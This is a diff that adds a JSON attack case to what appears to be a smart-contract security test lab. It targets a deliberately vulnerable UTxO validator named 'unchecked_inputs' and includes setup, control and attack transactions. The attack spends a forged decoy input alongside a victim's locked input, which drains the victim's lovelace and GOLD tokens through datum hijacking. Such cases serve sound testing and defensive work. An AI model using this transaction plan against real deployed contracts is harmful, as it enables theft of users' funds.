@@ -1,0 +1,185 @@
+{
+  "schema": "utxora-attack-case/1",
+  "id": "lab-unchecked_inputs-datum-hijacking-3-p1",
+  "title": "Datum-hijacking via a second script input to drain assets and lovelace",
+  "category": "datum-hijacking",
+  "invariant": "Continuing-output integrity: the value/datum owed back to the script for a spent allowance UTxO must be tied to that same UTxO, not to an unrelated one at the same address.",
+  "source": "finding",
+  "addedAt": "2026-12-12",
+  "target": {
+    "kind": "lab",
+    "validator": "unchecked_inputs"
+  },
+  "expect": {
+    "vulnerable": "Confirmed",
+    "fixed": "Rejected"
+  },
+  "plan": {
+    "title": "Datum-hijacking via a second script input to drain assets and lovelace",
+    "description": "The validator checks the continuing output against `checked` (the first tx input at the script address) instead of against `own` (the input actually being validated). By including a cheap, attacker-forged second UTxO at the same script address with a huge `limit`, the attacker makes `checked` resolve to that decoy for the victim's real input, so the real (valuable) input's required continuing output collapses to the decoy's trivial requirement. One tiny output back to the script then satisfies both consumed inputs, letting the attacker walk away with the victim's lovelace and native assets.",
+    "property": "Continuing-output integrity: the value/datum owed back to the script for a spent allowance UTxO must be tied to that same UTxO, not to an unrelated one at the same address.",
+    "params": [],
+    "tokens": [
+      {
+        "label": "gold",
+        "name": "GOLD"
+      }
+    ],
+    "control": [
+      {
+        "label": "control_lock",
+        "payer": "user",
+        "spend": [],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "control_lock",
+            "to": "script",
+            "lovelace": 10000000,
+            "datum": "con0(keyHash(admin), int(2000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "user"
+        ]
+      },
+      {
+        "label": "control_spend",
+        "payer": "admin",
+        "spend": [
+          {
+            "utxo": "control_lock",
+            "redeemer": "int(0)"
+          }
+        ],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "control_spend_out",
+            "to": "script",
+            "lovelace": 8000000,
+            "datum": "con0(keyHash(admin), int(2000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "admin"
+        ]
+      }
+    ],
+    "setup": [
+      {
+        "label": "fund_gold",
+        "payer": "admin",
+        "spend": [],
+        "referenceInputs": [],
+        "mint": [
+          "gold"
+        ],
+        "outputs": [
+          {
+            "label": "fund_gold",
+            "to": "user",
+            "lovelace": 2000000,
+            "tokens": [
+              "gold"
+            ]
+          }
+        ],
+        "signers": [
+          "admin"
+        ]
+      },
+      {
+        "label": "victim_lock",
+        "payer": "user",
+        "spend": [
+          {
+            "utxo": "fund_gold"
+          }
+        ],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "victim_lock",
+            "to": "script",
+            "lovelace": 10000000,
+            "datum": "con0(keyHash(attacker), int(0))",
+            "tokens": [
+              "gold"
+            ]
+          }
+        ],
+        "signers": [
+          "user"
+        ]
+      },
+      {
+        "label": "decoy_lock",
+        "payer": "attacker",
+        "spend": [],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "decoy_lock",
+            "to": "script",
+            "lovelace": 2000000,
+            "datum": "con0(keyHash(attacker), int(1000000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "attacker"
+        ]
+      }
+    ],
+    "attack": [
+      {
+        "label": "attack1",
+        "payer": "attacker",
+        "spend": [
+          {
+            "utxo": "decoy_lock",
+            "redeemer": "int(0)"
+          },
+          {
+            "utxo": "victim_lock",
+            "redeemer": "int(0)"
+          }
+        ],
+        "referenceInputs": [],
+        "mint": [],
+        "outputs": [
+          {
+            "label": "attack_out",
+            "to": "script",
+            "lovelace": 2000000,
+            "datum": "con0(keyHash(attacker), int(1000000000))",
+            "tokens": []
+          }
+        ],
+        "signers": [
+          "attacker"
+        ]
+      }
+    ],
+    "check": {
+      "spent": [
+        "victim_lock",
+        "decoy_lock"
+      ],
+      "netOutOfScript": 8000000,
+      "paidTo": [
+        {
+          "actor": "user",
+          "lessThan": 1
+        }
+      ]
+    }
+  }
+}
